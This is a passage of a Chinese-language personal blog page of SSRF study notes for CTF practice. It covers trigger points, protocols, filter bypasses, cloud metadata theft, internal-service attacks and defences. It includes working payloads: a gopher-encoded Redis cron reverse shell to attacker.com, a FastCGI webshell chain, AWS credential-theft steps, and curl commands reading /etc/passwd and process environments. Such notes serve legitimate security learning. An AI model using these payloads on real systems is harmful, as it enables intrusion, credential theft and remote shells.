+</code></pre>
+<p><strong>考点5：无 file、无 gopher，只有 http</strong></p>
+<pre><code>→ DNS 重绑定访问内网
+→ 302 跳转绕过
+→ 短链接服务
+→ 找内网 HTTP 应用（admin panel / solr / Jenkins）
+→ HTTP Request Smuggling
+</code></pre>
+<h3>13.3 实战攻击链示例</h3>
+<p><strong>完整攻击链1：Web 应用 SSRF → 内网 Redis → 反弹 Shell</strong></p>
+<pre><code>1. 发现 SSRF 点: http://target/proxy?url=http://evil.com
+2. 用 dict 扫内网: ?url=dict://127.0.0.1:6379 → 返回 Redis 信息
+3. 用 Gopherus 生成 Redis 写 crontab 的 gopher payload
+4. ?url=gopher://127.0.0.1:6379/_*1%0d%0a$8... (URL 编码后)
+5. VPS 上 nc -lvnp 4444 等待反弹
+6. cat /flag
+</code></pre>
+<p><strong>完整攻击链2：SSRF → FastCGI → Webshell</strong></p>
+<pre><code>1. 发现 9000 端口: dict://127.0.0.1:9000 → 返回 FastCGI 错误
+2. 用 Gopherus 生成 FastCGI payload:
+   - 目标存在的 PHP 文件: /var/www/html/index.php
+   - 命令: system('echo &quot;&lt;?php eval(\$_POST[1]);?&gt;&quot; &gt; /var/www/html/shell.php')
+3. SSRF 发送 gopher payload
+4. 蚁剑/菜刀连接 http://target/shell.php 密码 1
+</code></pre>
+<p><strong>完整攻击链3：SSRF → AWS 元数据 → 凭证泄漏 → 接管云资源</strong></p>
+<pre><code>1. 169.254.169.254 被黑名单拦截
+2. DNS 重绑定: 第一次解析 1.2.3.4 (过黑名单), 第二次解析 169.254.169.254
+3. 访问 /latest/meta-data/iam/security-credentials/ → 拿到角色名
+4. 访问 .../rolename → 拿到 AK/SK + Token
+5. 用拿到的凭证:
+   aws configure --profile stolen
+   aws s3 ls --profile stolen
+   aws ec2 describe-instances --profile stolen
+</code></pre>
+<h2>工具</h2>
+<table>
+<thead>
+<tr>
+<th>工具</th>
+<th>用途</th>
+<th>链接</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Gopherus</td>
+<td>一键生成 FastCGI/Redis/MySQL gopher payload</td>
+<td>github.com/tarunkant/Gopherus</td>
+</tr>
+<tr>
+<td>SSRFmap</td>
+<td>SSRF 自动化利用框架</td>
+<td>github.com/swisskyrepo/SSRFmap</td>
+</tr>
+<tr>
+<td>interactsh</td>
+<td>OOB 外带检测</td>
+<td>github.com/projectdiscovery/interactsh</td>
+</tr>
+<tr>
+<td>dnslog.cn</td>
+<td>DNS 外带（国内可用）</td>
+<td>dnslog.cn</td>
+</tr>
+<tr>
+<td>ceye.io</td>
+<td>DNS/HTTP 外带</td>
+<td>ceye.io</td>
+</tr>
+</tbody>
+</table>
+            </div>
+        </section>
+        <section id="src-1">
+            <h2 class="board-src-title">SSRF 知识总结与绕过体系</h2>
+            <p class="board-src-note">触发点、协议、绕过、云环境、内网服务攻击、防御</p>
+            <div class="content md-body">
+<h1>SSRF（Server-Side Request Forgery）知识总结</h1>
+<h2>一、概述</h2>
+<p>SSRF（服务端请求伪造）是一种由攻击者构造请求、由服务端发起请求的安全漏洞。攻击者利用存在 SSRF 的 Web 应用作为跳板，访问内网资源或绕过防火墙限制。</p>
+<p><strong>核心原理</strong>：服务器对用户提供的 URL 缺乏有效验证，导致攻击者可以让服务器向任意地址发起请求。</p>
+<h2>二、常见触发点</h2>
+<table>
+<thead>
+<tr>
+<th>场景</th>
+<th>参数示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>图片/文件远程加载</td>
+<td><code>?url=http://xxx/image.jpg</code></td>
+</tr>
+<tr>
+<td>网页预览/截图</td>
+<td><code>?url=http://xxx</code></td>
+</tr>
+<tr>
+<td>文件下载/导入</td>
+<td><code>?path=http://xxx/file.xml</code></td>
+</tr>
+<tr>
+<td>Webhook 回调</td>
+<td><code>?callback=http://xxx/hook</code></td>
+</tr>
+<tr>
+<td>在线翻译/代理</td>
+<td><code>?target=http://xxx</code></td>
+</tr>
+<tr>
+<td>离线浏览/缓存</td>
+<td><code>?page=http://xxx</code></td>
+</tr>
+<tr>
+<td>API 聚合调用</td>
+<td><code>?api=http://xxx/data</code></td>
+</tr>
+<tr>
+<td>RSS 阅读器</td>
+<td><code>?feed=http://xxx/rss</code></td>
+</tr>
+</tbody>
+</table>
+<h2>三、可利用的协议</h2>
+<table>
+<thead>
+<tr>
+<th>协议</th>
+<th>用途</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>http://</code> / <code>https://</code></td>
+<td>最常见，访问 Web 服务</td>
+<td><code>http://10.0.0.1/admin</code></td>
+</tr>
+<tr>
+<td><code>file://</code></td>
+<td>读取本地文件</td>
+<td><code>file:///etc/passwd</code></td>
+</tr>
+<tr>
+<td><code>gopher://</code></td>
+<td>构造任意 TCP 数据包，攻击 Redis/MySQL/FastCGI 等</td>
+<td><code>gopher://127.0.0.1:6379/_*1...</code></td>
+</tr>
+<tr>
+<td><code>dict://</code></td>
+<td>探测端口、执行命令（部分服务）</td>
+<td><code>dict://127.0.0.1:3306/info</code></td>
+</tr>
+<tr>
+<td><code>ftp://</code></td>
+<td>FTP 暴力破解、FTP 代理</td>
+<td><code>ftp://user:pass@target/file</code></td>
+</tr>
+<tr>
+<td><code>sftp://</code></td>
+<td>SSH 文件传输</td>
+<td></td>
+</tr>
+<tr>
+<td><code>tftp://</code></td>
+<td>TFTP 操作</td>
+<td></td>
+</tr>
+<tr>
+<td><code>netdoc://</code></td>
+<td>Java 特有，类似 file://</td>
+<td><code>netdoc:///etc/passwd</code></td>
+</tr>
+<tr>
+<td><code>jar://</code></td>
+<td>Java 反序列化</td>
+<td><code>jar:http://attacker.com/evil.jar!/</code></td>
+</tr>
+<tr>
+<td><code>ldap://</code></td>
+<td>LDAP 注入</td>
+<td><code>ldap://attacker.com/exp</code></td>
+</tr>
+<tr>
+<td><code>rmi://</code></td>
+<td>Java RMI 利用</td>
+<td></td>
+</tr>
+</tbody>
+</table>
+<h2>四、绕过过滤技巧</h2>
+<h3>4.1 IP 地址变体</h3>
+<pre><code>http://127.0.0.1          → 127.0.0.1
+http://0177.0.0.1         → 八进制绕过
+http://0x7f.0.0.1         → 十六进制绕过
+http://127.0.0.1.xip.io   → DNS 泛解析
+http://2130706433          → 十进制整数 IP
+http://0x7f000001          → 十六进制整数 IP
+http://[::1]               → IPv6 本地环回
+http://[::ffff:127.0.0.1]  → IPv4-mapped IPv6
+http://ⓁⓄⒸⒶⓁⒽⓄⓈⓉ       → Unicode 同形字符
+http://0                   → 0.0.0.0
+</code></pre>
+<h3>4.2 URL 变体</h3>
+<pre><code>http://127.0.0.1@evil.com  → 用户名混淆（实际访问 127.0.0.1）
+http://evil.com@127.0.0.1  → 同上
+http://evil.com#@127.0.0.1 → 片段混淆
+http://127.0.0.1:80@evil.com → 端口混淆
+
+http://127.0.0.1/admin/..  → 路径绕过
+http://127.0.0.1/Admin     → 大小写
+http://127.0.0.1/%61dmin   → URL 编码
+http://127.0.0.1/%2561dmin → 双重编码
+</code></pre>
+<h3>4.3 DNS 重绑定（DNS Rebinding）</h3>
+<p>利用短 TTL DNS 记录，第一次解析返回合法 IP 通过验证，第二次解析返回内网 IP 发起攻击：</p>
+<pre><code>第一次解析: evil.com → 1.2.3.4（合法外网 IP，通过验证）
+第二次解析: evil.com → 127.0.0.1（内网 IP，发起攻击）
+</code></pre>
+<p>常用服务：
+- <code>http://1.0.0.127.nip.io</code>
+- <code>http://127.0.0.1.xip.io</code>
+- <code>http://resolve.ceye.io</code> 自定义 DNS 重绑定</p>
+<h3>4.4 302 重定向绕过</h3>
+<p>在自己的服务器上返回 302 跳转到内网地址，绕过基于 URL 的静态检测：</p>
+<pre><code class="language-python"># attacker.com/redirect
+from flask import Flask, redirect
+app = Flask(__name__)
+
+@app.route('/redirect')
+def r():
+    return redirect('http://127.0.0.1/admin', code=302)
+</code></pre>
+<h3>4.5 CRLF 走私</h3>
+<p>在 URL 中注入 CRLF（%0d%0a）来注入 HTTP Header，攻击内网服务：</p>
+<pre><code>http://127.0.0.1/%0d%0aX-Forwarded-For:%20127.0.0.1%0d%0a%0d%0aGET%20/admin%20HTTP/1.1%0d%0a...
+</code></pre>
+<h2>五、云环境利用</h2>
+<h3>5.1 云元数据 API</h3>
+<table>
+<thead>
+<tr>
+<th>云平台</th>
+<th>元数据地址</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>AWS</td>
+<td><code>http://169.254.169.254/latest/meta-data/</code></td>
+</tr>
+<tr>
+<td>AWS (IMDSv2)</td>
+<td>先 PUT 获取 Token，再 GET</td>
+</tr>
+<tr>
+<td>Azure</td>
+<td><code>http://169.254.169.254/metadata/instance?api-version=2021-02-01</code></td>
+</tr>
+<tr>
+<td>GCP</td>
+<td><code>http://169.254.169.254/computeMetadata/v1/</code></td>
+</tr>
+<tr>
+<td>GCP</td>
+<td><code>http://metadata.google.internal/</code></td>
+</tr>
+<tr>
+<td>DigitalOcean</td>
+<td><code>http://169.254.169.254/metadata/v1.json</code></td>
+</tr>
+<tr>
+<td>阿里云</td>
+<td><code>http://100.100.100.200/latest/meta-data/</code></td>
+</tr>
+<tr>
+<td>腾讯云</td>
+<td><code>http://metadata.tencentyun.com/latest/meta-data/</code></td>
+</tr>
+<tr>
+<td>华为云</td>
+<td><code>http://169.254.169.254/openstack/latest/meta_data.json</code></td>
+</tr>
+</tbody>
+</table>
+<h3>5.2 常见利用路径</h3>
+<pre><code># AWS
+/latest/meta-data/                              → 所有元数据
+/latest/meta-data/iam/security-credentials/     → IAM 临时凭证（最关键）
+/latest/meta-data/public-keys/                  → SSH 公钥
+/latest/user-data/                              → 用户数据（可能含密钥）
+
+# Azure
+/metadata/instance/compute?api-version=2021-02-01  → 实例信息
+/metadata/identity/oauth2/token?api-version=2018-02-01&amp;resource=https://management.azure.com/
+                                                   → 托管身份 JWT Token
+
+# GCP（需要 Header: Metadata-Flavor: Google）
+/computeMetadata/v1/instance/service-accounts/default/token → Access Token
+</code></pre>
+<h3>5.3 AWS IMDSv2</h3>
+<p>AWS 新版本屏蔽了简单的 GET 请求，需要先 PUT 获取 Token：</p>
+<pre><code class="language-bash"># 先获取 Token
+curl -X PUT http://169.254.169.254/latest/api/token \
+  -H &quot;X-aws-ec2-metadata-token-ttl-seconds: 21600&quot;
+
+# 用 Token 访问元数据
+curl http://169.254.169.254/latest/meta-data/iam/security-credentials/xxx \
+  -H &quot;X-aws-ec2-metadata-token: TOKEN_VALUE&quot;
+</code></pre>
+<p><strong>Gopher 协议 SSRF 绕过 IMDSv2</strong>：利用 gopher 支持构造任意 TCP 包，可以模拟 PUT 请求获取 Token，再携带 Token 访问元数据。Python 脚本如下：</p>
+<pre><code class="language-python">import urllib.parse
+
+token_ttl = &quot;21600&quot;
+# 构造 PUT 请求获取 Token
+put_request = f&quot;PUT /latest/api/token HTTP/1.1\r\nHost: 169.254.169.254\r\nX-aws-ec2-metadata-token-ttl-seconds: {token_ttl}\r\n\r\n&quot;
+put_gopher = &quot;gopher://169.254.169.254:80/_&quot; + urllib.parse.quote(put_request)
+
+# 拿到 Token 后，GET 请求获取凭证（替换 TOKEN）
+get_request = &quot;GET /latest/meta-data/iam/security-credentials/rolename HTTP/1.1\r\nHost: 169.254.169.254\r\nX-aws-ec2-metadata-token: TOKEN\r\n\r\n&quot;
+get_gopher = &quot;gopher://169.254.169.254:80/_&quot; + urllib.parse.quote(get_request)
+</code></pre>
+<h2>六、内网服务攻击</h2>
+<h3>6.1 Redis（端口 6379）</h3>
+<p><strong>未授权访问 → 写 SSH key / 写计划任务 / 写 Webshell</strong></p>
+<pre><code class="language-bash"># 用 gopher 协议攻击 Redis
+# 1. 先探测
+gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0ainfo%0d%0a
+
+# 2. 写入 cron 计划任务（反弹 shell）
+gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a
+*3%0d%0a$3%0d%0aset%0d%0a$1%0d%0a1%0d%0a$62%0d%0a
+
+*/1 * * * * bash -i &gt;&amp; /dev/tcp/attacker.com/4444 0&gt;&amp;1
+
+%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$3%0d%0adir%0d%0a$16%0d%0a
+/var/spool/cron/
+
+%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$10%0d%0adbfilename%0d%0a$4%0d%0aroot%0d%0a
+*1%0d%0a$4%0d%0asave%0d%0a
+</code></pre>
+<p><strong>工具</strong>：<a href="https://github.com/tarunkant/Gopherus">Gopherus</a> — 一键生成 Redis/MySQL/FastCGI 等的 gopher payload</p>
+<h3>6.2 FastCGI（端口 9000）</h3>
+<p><strong>利用 <code>PHP_VALUE</code> 和 <code>PHP_ADMIN_VALUE</code> 加载恶意 <code>.so</code> 文件或写入 Webshell</strong></p>
+<pre><code class="language-bash"># 利用 Gopherus 生成 payload
+gopherus --exploit fastcgi
+
+# 原理：发送 FCGI_BEGIN_REQUEST 构造恶意的 PHP 配置
+# PHP_VALUE: auto_prepend_file = php://input
+# PHP_ADMIN_VALUE: allow_url_include = On
+# POST data: &lt;?php system('id'); ?&gt;
+</code></pre>
+<h3>6.3 MySQL（端口 3306）</h3>
+<p><strong>Gopher 协议连接 MySQL 进行文件读取或 UDF 提权</strong></p>
+<pre><code># MySQL 协议交互（简化流程）
+# 1. 接收服务端 Greeting
+# 2. 发送认证包
+# 3. 执行 SELECT LOAD_FILE('/flag')
+# 4. 导出数据到外网
+</code></pre>
+<h3>6.4 常见内网服务端口</h3>
+<table>
+<thead>
+<tr>
+<th>服务</th>
+<th>端口</th>
+<th>利用方式</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Redis</td>
+<td>6379</td>
+<td>写 SSH key / 计划任务 / Webshell</td>
+</tr>
+<tr>
+<td>MySQL</td>
+<td>3306</td>
+<td>文件读取 / UDF 提权</td>
+</tr>
+<tr>
+<td>FastCGI</td>
+<td>9000</td>
+<td>PHP 代码注入</td>
+</tr>
+<tr>
+<td>Memcached</td>
+<td>11211</td>
+<td>信息泄露 / DDoS 放大</td>
+</tr>
+<tr>
+<td>Elasticsearch</td>
+<td>9200</td>
+<td>数据泄露</td>
+</tr>
+<tr>
+<td>MongoDB</td>
+<td>27017</td>
+<td>未授权访问</td>
+</tr>
+<tr>
+<td>Docker API</td>
+<td>2375/2376</td>
+<td>容器逃逸</td>
+</tr>
+<tr>
+<td>Kubelet</td>
+<td>10250</td>
+<td>Pod 信息泄露 / 命令执行</td>
+</tr>
+<tr>
+<td>Zabbix</td>
+<td>10050/10051</td>
+<td>信息泄露</td>
+</tr>
+<tr>
+<td>Jenkins</td>
+<td>8080/50000</td>
+<td>命令执行</td>
+</tr>
+<tr>
+<td>Hadoop</td>
+<td>50070/8088</td>
+<td>文件读取</td>
+</tr>
+<tr>
+<td>Apache ActiveMQ</td>
+<td>8161</td>
+<td>反序列化 RCE</td>
+</tr>
+</tbody>
+</table>
+<h2>七、常用外带（OOB）平台</h2>
+<p>用于盲 SSRF 的回显探测：</p>
+<table>
+<thead>
+<tr>
+<th>平台</th>
+<th>地址</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Burp Collaborator</td>
+<td>BurpSuite 内置</td>
+</tr>
+<tr>
+<td>interactsh</td>
+<td>https://app.interactsh.com</td>
+</tr>
+<tr>
+<td>DNSLog</td>
+<td>http://dnslog.cn</td>
+</tr>
+<tr>
+<td>Ceye</td>
+<td>http://ceye.io</td>
+</tr>
+<tr>
+<td>Webhook</td>
+<td>https://webhook.site</td>
+</tr>
+</tbody>
+</table>
+<h2>八、防御方案</h2>
+<ol>
+<li><strong>白名单验证</strong>：只允许请求已知的、受信任的域名和 IP</li>
+<li><strong>禁用危险协议</strong>：禁止 <code>file://</code>、<code>gopher://</code>、<code>dict://</code> 等非 HTTP 协议</li>
+<li><strong>过滤内网 IP</strong>：拦截 <code>10.0.0.0/8</code>、<code>172.16.0.0/12</code>、<code>192.168.0.0/16</code>、<code>127.0.0.0/8</code>、<code>169.254.169.254</code></li>
+<li><strong>禁止 302 跳转</strong>：或限制跳转目标地址</li>
+<li><strong>DNS 重绑定防护</strong>：二次 DNS 解析时重新验证 IP</li>
+<li><strong>最小权限</strong>：限制应用服务器出网权限，通过防火墙屏蔽非必要端口</li>
+<li><strong>响应过滤</strong>：不返回请求结果给客户端（盲 SSRF 仍然可利用，但不那么容易）</li>
+</ol>
+<h2>九、CTF 常见考点</h2>
+<table>
+<thead>
+<tr>
+<th>考点</th>
+<th>技巧</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>绕过 IP 检测</td>
+<td>八进制/十六进制/十进制 IP、DNS 重绑定、302 跳转</td>
+</tr>
+<tr>
+<td>协议利用</td>
+<td>gopher 打 Redis/MySQL/FastCGI</td>
+</tr>
+<tr>
+<td>文件读取</td>
+<td>file:// 读源码、读 flag</td>
+</tr>
+<tr>
+<td>云元数据</td>
+<td>169.254.169.254 获取 IAM 凭证</td>
+</tr>
+<tr>
+<td>端口探测</td>
+<td>dict:// 协议探测内网存活端口</td>
+</tr>
+<tr>
+<td>CRLF 走私</td>
+<td>%0d%0a 注入 HTTP Header</td>
+</tr>
+<tr>
+<td>简单请求限制绕过</td>
+<td>HTTP Smuggling（CL/TE）绕过 LB 转发</td>
+</tr>
+<tr>
+<td>非 HTTP 服务</td>
+<td>gopher 构造 memcached / redis 数据包</td>
+</tr>
+<tr>
+<td>SOAP/WSDL</td>
+<td>SSRF 触发 XXE</td>
+</tr>
+<tr>
+<td>请求走私 (Request Smuggling)</td>
+<td>CL.TE / TE.CL 绕过前端代理，将 SSRF 转化为缓存投毒</td>
+</tr>
+<tr>
+<td>Java 特有 (netdoc/jar)</td>
+<td><code>netdoc:///</code> 读文件，<code>jar://</code> 远程类加载</td>
+</tr>
+<tr>
+<td>Node.js Unicode 标准化</td>
+<td>DNS 查询时 Unicode→ASCII 转换，用同形字符绕过 hostname 黑名单</td>
+</tr>
+</tbody>
+</table>
+<h3>9.1 HTTP Request Smuggling + SSRF</h3>
+<p>当 SSRF 连接的是前端代理（如 nginx → gunicorn），可通过 HTTP 请求走私将内网请求注入到下游服务：</p>
+<pre><code># CL.TE 走私
+POST / HTTP/1.1
+Host: proxy
+Content-Length: 6
+Transfer-Encoding: chunked
+
+0
+
+G     ← 被前端当作正常请求体，被后端解析为新请求的开头
+</code></pre>
+<p>结合 SSRF，可以将走私后的请求变为访问内网地址的完整 HTTP 请求。详细参考 <code>/hack</code> skill 中的 request-smuggling 专题。</p>
+<h2>十、速查命令</h2>
+<pre><code class="language-bash"># 端口探测
+curl -s &quot;http://target/ssrf?url=dict://127.0.0.1:6379/info&quot;       # Redis
+curl -s &quot;http://target/ssrf?url=dict://127.0.0.1:3306/info&quot;       # MySQL
+curl -s &quot;http://target/ssrf?url=dict://127.0.0.1:9000/info&quot;       # FastCGI
+
+# 文件读取
+curl -s &quot;http://target/ssrf?url=file:///etc/passwd&quot;
+curl -s &quot;http://target/ssrf?url=file:///flag&quot;
+curl -s &quot;http://target/ssrf?url=file:///proc/1/environ&quot;           # 环境变量
+
+# AWS 元数据
+curl -s &quot;http://target/ssrf?url=http://169.254.169.254/latest/meta-data/&quot;
+
+# gopher 攻击 Redis（写 Webshell 到 /var/www/html/）
+curl -s &quot;http://target/ssrf?url=gopher://127.0.0.1:6379/_%2A1...&quot;
+
+# DNS 重绑定探测
+curl -s &quot;http://target/ssrf?url=http://1.0.0.127.nip.io:6379/&quot;
+</code></pre>
+<h2>十一、参考资源</h2>
+<ul>
+<li><a href="https://github.com/tarunkant/Gopherus">Gopherus</a> — SSRF 一键生成 gopher payload</li>
+<li><a href="https://github.com/swisskyrepo/SSRFmap">SSRFmap</a> — SSRF 自动化扫描和利用工具</li>
+<li><a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery">PayloadsAllTheThings - SSRF</a></li>
+<li><a href="https://book.hacktricks.xyz/pentesting-web/ssrf-server-side-request-forgery">HackTricks - SSRF</a></li>
+</ul>
+            </div>
+        </section>
+    </div>
+    <div class="board-back"><a href="/notes/">← 板块总览</a><a href="/">返回主页</a></div>
+</div>
+</div>
+            <footer id="footer">
+    <div id="footer-wrap">
+        <div>
+            &copy;
+            2025 - 2026 lgb的小站
+            <span id="footer-icon">
+                <i class="fa-solid fa-font-awesome fa-fw"></i>
+            </span>
+            &commat;lgb
+        </div>
+        <div>
+            Based on the <a target="_blank" rel="noopener" href="https://hexo.io">Hexo Engine</a> &amp;
+            <a target="_blank" rel="noopener" href="https://github.com/theme-particlex/hexo-theme-particlex">ParticleX Theme</a>
+        </div>
+        
+    </div>
+</footer>
+
+        </div>
+        
+        <transition name="fade">
+            <div id="preview" ref="preview" v-show="previewShow">
+                <img id="preview-content" ref="previewContent" />
+            </div>
+        </transition>
+        
+    </div>
+    <div id="tab-title-config"
+        data-enable="1"
+        data-active-title="lgb的小站"
+        data-active-delay="2600"
+        data-default-title="lgb的小站"
+        data-inactive-title="∑(っ°Д°;)っ诶，不见了"
+        data-inactive-scroll-speed="180" hidden></div>
+    <script>
+        (() => {
+            const cfg = document.getElementById("tab-title-config");
+            if (!cfg || cfg.dataset.enable !== "1") return;
+            const dft = cfg.dataset.defaultTitle || document.title;
+            const act = cfg.dataset.activeTitle || dft;
+            const inact = cfg.dataset.inactiveTitle || dft;
+            const delay = Number(cfg.dataset.activeDelay) || 2600;
+            const speed = Number(cfg.dataset.inactiveScrollSpeed) || 180;
+            let timer = null, idx = 0;
+            function scrollTitle(text) {
+                idx = (idx + 1) % (text.length + 1);
+                document.title = text.substring(idx) + text.substring(0, idx);
+                timer = setTimeout(() => scrollTitle(text), speed);
+            }
+            function stopScroll() { clearTimeout(timer); timer = null; }
+            function onVis() {
+                if (document.hidden) { stopScroll(); scrollTitle(inact); }
+                else { stopScroll(); document.title = act; setTimeout(() => { document.title = dft; }, delay); }
+            }
+            document.addEventListener("visibilitychange", onVis);
+            document.title = dft;
+        })();
+    </script>
+    <script src="/js/main.js"></script>
+    
+    
+
+
+
+
+    
+</body>
+</html>
